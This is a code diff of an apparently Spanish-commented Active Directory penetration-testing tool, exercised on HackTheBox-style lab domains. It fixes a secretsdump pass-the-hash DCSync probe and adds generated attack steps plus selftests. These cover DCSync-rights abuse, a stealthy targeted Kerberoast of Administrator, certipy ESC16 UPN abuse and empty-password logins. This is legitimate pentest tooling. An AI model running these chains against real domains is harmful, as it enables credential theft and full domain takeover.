                     # ESC7 (+ G8 certsync): eres CA manager (ManageCA/ManageCertificates). Flujo
                     # multi-paso con 'certipy ca' (add-officer → habilitar SubCA → pedir → aprobar tu
                     # propia petición). Con la clave de la CA respaldada ('certipy ca -backup') puedes
@@ -15733,10 +16004,16 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
             # (RPC_S_ACCESS_DENIED) y no imprime la línea de krbtgt.
             secretsdump = _secretsdump_bin()
             if secretsdump and domain:
-                auth_s = ["-hashes", secret] if is_hash else []
+                # pass-the-hash: impacket-secretsdump hace 'options.hashes.split(":")' → EXIGE el
+                # formato 'LM:NT'. Se EJECUTABA '-hashes <NT>' SIN los dos puntos (visto en vivo en
+                # fluffy.htb/commands.log L1800) → ValueError "not enough values to unpack" y el probe
+                # de DCSync REVENTABA antes de conectar (fallo silencioso: parecía "sin DCSync" por
+                # argumento malformado, no por acceso denegado). Se paddea con el LM vacío igual que
+                # GetUserSPNs/GetNPUsers (ver _LM_HASH_EMPTY arriba).
+                auth_s = ["-hashes", f"{_LM_HASH_EMPTY}:{secret}"] if is_hash else []
                 real_target = f"{domain}/{u}:{'' if is_hash else (secret or '')}@{ip}"
                 shown_target = f"{domain}/{shlex.quote(u)}:{_url_sec(secret, is_hash)}@{ip}"
-                shown_hs = "-hashes *** " if is_hash else ""
+                shown_hs = "-hashes *** " if is_hash else ""   # misma convención que GetUserSPNs/GetNPUsers
                 rc, out = _run_capture_retry(
                     [secretsdump] + auth_s + ["-just-dc-user", "krbtgt", "-target-ip", ip, real_target],
                     timeout=90, quiet=True)
@@ -15774,6 +16051,26 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                         f"KRB5CCNAME=Administrator.ccache impacket-psexec -k -no-pass {domain}/Administrator@NETBIOS-DEL-DC.{domain}"
                         f"   # usa el ticket forjado: shell en el DC por Kerberos (necesita el FQDN del DC en "
                         f"/etc/hosts y el reloj sincronizado: sudo ntpdate {ip})")
+                else:
+                    # AD#4: ESTA credencial no hace DCSync (lo normal). Pero QUIÉN sí puede (derechos
+                    # de replicación en la raíz del dominio) es una vía directa a DA: si controlas —o
+                    # puedes controlar— uno de esos principals, es DCSync. Resolverlo exige leer el
+                    # nTSecurityDescriptor de la raíz (SD binario → no en Python puro, igual que
+                    # RBCD/ESC5): se delega la enumeración a BloodHound/daclread. Solo lectura; un
+                    # único next-step para no inflar el informe.
+                    if _add_once(res, "info",
+                                 f"AD (cred {u}): esta credencial NO tiene DCSync (probado arriba). Enumera QUIÉN sí "
+                                 "lo tiene (DS-Replication-Get-Changes[-All] en la raíz del dominio): si controlas o "
+                                 "puedes apropiarte de uno de esos principals, es DCSync → compromiso del dominio",
+                                 "dcsync-principals-enum", seen):
+                        res["next"].append(
+                            f"nxc ldap {ip} {shown_auth} -M daclread -o TARGET_DN={shlex.quote(base_dn.upper())} "
+                            "ACTION=read RIGHTS=DCSync   # ¿QUIÉN tiene derechos de replicación (DCSync) sobre la raíz "
+                            "del dominio? — principals no estándar ahí = vía a DA si los controlas (solo lectura)")
+                        res["next"].append(
+                            "# en BloodHound: 'Find Principals with DCSync Rights' (query preconstruida) — cruza el "
+                            "resultado con las cuentas que ya controlas o sobre las que tienes ACEs; si hay camino, "
+                            "'bloodyAD ... add dcsync ME' (si tienes WriteDacl sobre el dominio) o apodérate del principal")
             elif secretsdump and not domain:
                 res["next"].append(
                     f"{secretsdump} -just-dc-user krbtgt DOMINIO/{shlex.quote(u)}:*** @{ip}   # DCSync-rights "
@@ -20083,6 +20380,16 @@ def selftest():
     assert "certipy shadow auto -u CT059@inlanefreight.local -p charlie1 -account Administrator -dc-ip 172.16.7.3" in _acl_sh_next, _acl_sh_next
     assert "gMSA/cuenta de equipo o exige smart card" in _acl_sh_next, _acl_sh_next
     assert not any("certipy shadow auto" in n for n in _acl_res["next"]), _acl_res["next"]   # WriteDACL-only: no aplica
+    # AD#6: Kerberoast DIRIGIDO como alternativa SIGILOSA a 'set password' cuando hay GenericWrite/
+    # GenericAll sobre la cuenta (aquí GenericAll directo). 4 pasos: planta SPN → GetUserSPNs
+    # -request-user → hashcat 13100 → LIMPIEZA (quita el SPN). No le toca la contraseña → el dueño
+    # no se entera. Mismo gating que Shadow Creds: con WriteDACL-only (_acl_res) NO debe aparecer.
+    assert "Kerberoast dirigido (SIGILOSO" in _acl_sh_next, _acl_sh_next
+    assert "set object Administrator servicePrincipalName -v HTTP/kerb.inlanefreight.local" in _acl_sh_next, _acl_sh_next
+    assert "-request-user Administrator -dc-ip 172.16.7.3 -outputfile tgs_Administrator.hash" in _acl_sh_next, _acl_sh_next
+    assert "hashcat -m 13100 tgs_Administrator.hash" in _acl_sh_next, _acl_sh_next
+    assert "servicePrincipalName   # 4) LIMPIEZA" in _acl_sh_next, _acl_sh_next   # el SPN se quita al final
+    assert not any("Kerberoast dirigido" in n for n in _acl_res["next"]), _acl_res["next"]   # WriteDACL-only: no aplica
 
     # P2 (operator-asked, visto en vivo HTB Forest): técnica de 2 saltos "WriteDacl heredado →
     # auto-concesión de DCSync" — controlas un grupo NO de alto valor ('Exchange Windows
@@ -21111,6 +21418,89 @@ def selftest():
     # enumerada es password spraying directo, el operador pidió que fuera más visible. Y lleva tip.
     assert any(s == "alta" and "sin bloqueo de cuentas" in t for s, t in _ad["findings"])
     assert _tip_for("AD (cred x): sin bloqueo de cuentas (lockout None/0) → el password spraying no bloquea cuentas") is not None
+
+    # AD#2: --admin-count → lista consolidada de cuentas protegidas (adminCount=1) como hallazgo
+    # 'info'. nxc imprime el sAMAccountName solo (una por línea tras el prefijo), mismo parser que
+    # --users. Antes corría pero su salida solo quedaba en el output crudo, sin hallazgo dedicado.
+    _ad_ac = _fp("reuse", "x", [445])
+    _ac_out = ("LDAP 10.0.0.1 389 DC01  Administrator\n"
+               "LDAP 10.0.0.1 389 DC01  krbtgt\n"
+               "LDAP 10.0.0.1 389 DC01  jadmin\n"
+               "LDAP 10.0.0.1 389 DC01  DC01$\n")   # el equipo ($) lo descarta _parse_nxc_userlist
+    _surface_ad_enum(_ad_ac, "wwhite", "--admin-count", _ac_out, ip="10.0.0.1")
+    assert any(s == "info" and "adminCount=1" in t and "Administrator" in t and "jadmin" in t
+               and "objetivos prioritarios" in t for s, t in _ad_ac["findings"]), _ad_ac["findings"]
+    assert "admincount-list" in str(_ad_ac["findings"]) or any("adminCount=1" in t for _s, t in _ad_ac["findings"])
+
+    # AD#3: --password-not-required → usuarios (NO equipos) con PASSWD_NOTREQD = admiten contraseña
+    # VACÍA. Con alguno HABILITADO es 'alta' y emite el test de login con pw vacía (paso MANUAL,
+    # adivina una credencial → next-step, no se ejecuta). Los '$' (equipos) se separan (ya pre2k).
+    _ad_pnr = _fp("reuse", "x", [445])
+    _pnr_out = ("LDAP 10.0.0.1 389 DC01  User: svc-legacy Status: enabled\n"
+                "LDAP 10.0.0.1 389 DC01  User: olduser Status: disabled\n"
+                "LDAP 10.0.0.1 389 DC01  User: WS01$ Status: enabled\n")   # equipo → se descarta
+    _surface_ad_enum(_ad_pnr, "wwhite", "--password-not-required", _pnr_out, ip="10.0.0.1")
+    assert any(s == "alta" and "PASSWD_NOTREQD" in t and "svc-legacy" in t and "1 habilitado" in t
+               for s, t in _ad_pnr["findings"]), _ad_pnr["findings"]
+    assert not any("WS01$" in t for _s, t in _ad_pnr["findings"])   # el equipo no cuenta
+    assert any("nxc smb 10.0.0.1 -u 'svc-legacy' -p ''" in n and "PASSWD_NOTREQD" in n
+               for n in _ad_pnr["next"]), _ad_pnr["next"]
+    # solo deshabilitados → 'media', sin test de login (no hay cuenta viva que probar)
+    _ad_pnr2 = _fp("reuse", "x", [445])
+    _surface_ad_enum(_ad_pnr2, "wwhite", "--password-not-required",
+                     "LDAP 10.0.0.1 389 DC01  User: ghost Status: disabled\n", ip="10.0.0.1")
+    assert any(s == "media" and "PASSWD_NOTREQD" in t for s, t in _ad_pnr2["findings"]), _ad_pnr2["findings"]
+    assert not any("-p ''" in n for n in _ad_pnr2["next"])
+
+    # _parse_pwd_not_required: parser puro del formato 'User: <name> Status: <enabled|disabled>'
+    assert _parse_pwd_not_required(_pnr_out) == [("svc-legacy", "enabled"), ("olduser", "disabled"), ("WS01$", "enabled")]
+    assert _parse_pwd_not_required("") == []
+    # LAPSv1 (usuario vacío = 15 espacios): _LAPS_HIT_RE no debe comerse la entrada (bug real)
+    assert _parse_laps_hits("Computer:PC01 User:                Password:Secr3t!") == [("PC01", "Secr3t!")]
+    assert _parse_laps_hits("Computer:PC02 User:admin Password:Adm1nPw") == [("PC02", "Adm1nPw")]   # v2 con usuario
+
+    # AD#7: _filetime_to_unix + _parse_stale_computers (pwdLastSet MUY antiguo en EQUIPOS). FILETIME
+    # determinista (now_epoch se pasa, no se lee el reloj). 0 = 'cambiar en próximo login' → None.
+    assert _filetime_to_unix("0") is None and _filetime_to_unix("-5") is None   # no-fecha
+    assert _filetime_to_unix("abc") is None and _filetime_to_unix(None) is None   # no-entero
+    # 131092128000000000 (100 ns desde 1601) = 2016-06-01 00:00:00 UTC = 1464739200 epoch unix
+    assert abs(_filetime_to_unix("131092128000000000") - 1464739200) < 2, _filetime_to_unix("131092128000000000")
+    _now = 1700000000   # 2023-11-14; una pwdLastSet de 2016 son ~7 años → MUY antiguo (>365 d)
+    _stale_ldif = (
+        "dn: CN=OLDPC,CN=Computers,DC=dom,DC=htb\n"
+        "sAMAccountName: OLDPC$\n"
+        "pwdLastSet: 131092128000000000\n"       # 2016 → stale
+        "\n"
+        "dn: CN=FRESHPC,CN=Computers,DC=dom,DC=htb\n"
+        "sAMAccountName: FRESHPC$\n"
+        f"pwdLastSet: {int((_now - 10*86400 + _WINDOWS_EPOCH_OFFSET) * 10_000_000)}\n"   # hace 10 d → NO stale
+        "\n"
+        "dn: CN=NEVER,CN=Computers,DC=dom,DC=htb\n"
+        "sAMAccountName: NEVER$\n"
+        "pwdLastSet: 0\n")                        # 0 → descartada
+    _stale = _parse_stale_computers(_stale_ldif, _now)
+    assert [n for n, _a in _stale] == ["OLDPC$"], _stale   # solo la de 2016, con '$' garantizado
+    assert _stale[0][1] > 365 * 5   # ~7 años en días
+    assert _parse_stale_computers("", _now) == []
+
+    # AD#1: _parse_gpos (enumeración de GPOs; cn = GUID que pide pygpoabuse -gpo-id). Solo ENUMERA;
+    # quién puede escribir se resuelve con daclread/BloodHound (SD binario, fuera de Python puro).
+    _gpo_ldif = (
+        "dn: CN={31B2F340-016D-11D2-945F-00C04FB984F9},CN=Policies,CN=System,DC=dom,DC=htb\n"
+        "cn: {31B2F340-016D-11D2-945F-00C04FB984F9}\n"
+        "displayName: Default Domain Policy\n"
+        "gPCFileSysPath: \\\\dom.htb\\SysVol\\dom.htb\\Policies\\{31B2F340-016D-11D2-945F-00C04FB984F9}\n"
+        "\n"
+        "dn: CN={AAAA1111-2222-3333-4444-555566667777},CN=Policies,CN=System,DC=dom,DC=htb\n"
+        "cn: {AAAA1111-2222-3333-4444-555566667777}\n"
+        "displayName: Workstations Hardening\n"
+        "gPCFileSysPath: \\\\dom.htb\\SysVol\\dom.htb\\Policies\\{AAAA1111-2222-3333-4444-555566667777}\n")
+    _gpos = _parse_gpos(_gpo_ldif)
+    assert len(_gpos) == 2 and _gpos[1]["name"] == "Workstations Hardening", _gpos
+    assert _gpos[1]["guid"] == "{AAAA1111-2222-3333-4444-555566667777}" and _gpos[1]["path"].endswith("}")
+    assert _parse_gpos("") == []
+    # bloque sin cn (no es GPO) se salta; name cae al guid si no hay displayName
+    assert _parse_gpos("dn: x\ncn: {GUID-ONLY}\n")[0]["name"] == "{GUID-ONLY}"
 
     # _surface_ad_enum en un MEMBER SERVER (is_dc=False): --users va contra el SAM LOCAL, no el
     # dominio → las 4 cuentas (Administrator/Guest/DefaultAccount/WDAGUtilityAccount) son LOCALES,
@@ -23337,8 +23727,10 @@ def selftest():
     # comprueba que la enum usa la credencial (su -p apunta al fichero temporal, no a ''), que
     # el secreto NUNCA va en el argv, y que el roasting/los shares salen como hallazgo.
     _enr_cmds = []
+    # '--trusted-for-delegation' se RETIRÓ (nxc lo dejó como stub '[REMOVED]'); ya no está en el loop
+    # de módulos ni, por tanto, aquí. Delegación → ldapsearch unconstrained/constrained de _creds_enum.
     _ENUM_MODS = ("--shares", "--users", "--groups", "--pass-pol", "--rid-brute", "--admin-count",
-                  "--trusted-for-delegation", "--password-not-required", "--spider")
+                  "--password-not-required", "--spider")
 
     def _fake_enrich_rc(cmd, timeout=None, quiet=False, **kw):
         _enr_cmds.append(cmd)
@@ -23665,8 +24057,10 @@ def selftest():
     assert any("-application-policies 'Client Authentication'" in n for n in _esc15)        # escenario A
     assert any("-application-policies 'Certificate Request Agent'" in n for n in _esc15)    # escenario B
     assert not any("--application-policies" in n for n in _mefind["next"])   # NUNCA doble guion (bug de muchas guías)
-    # 2.21.0 G14: ESC16 — como ESC9 pero a nivel CA (cualquier plantilla de auth cliente)
-    assert any("ESC16" in n and "-upn administrator " in n and "-user VICTIMA update" in n for n in _mefind["next"])
+    # 2.21.0 G14: ESC16 — como ESC9 pero a nivel CA (cualquier plantilla de auth cliente). UPN
+    # COMPLETO ('administrator@dominio'): el pelado dio constraint-violation en vivo (fluffy).
+    assert any("ESC16" in n and "-upn administrator@" in n and "-user VICTIMA update" in n for n in _mefind["next"])
+    assert not any("ESC16" in n and "-upn administrator -user" in n for n in _mefind["next"])   # ya NO pelado
     # 2.21.0 G15: recordatorio ÚNICO de los ESC que certipy find NO detecta (ESC5/10/12/14)
     _blind = [n for n in _mefind["next"] if "NO detecta ESC5/ESC10/ESC12/ESC14" in n]
     assert len(_blind) == 1 and "altSecurityIdentities" in _blind[0] and "-ldap-shell" in _blind[0]
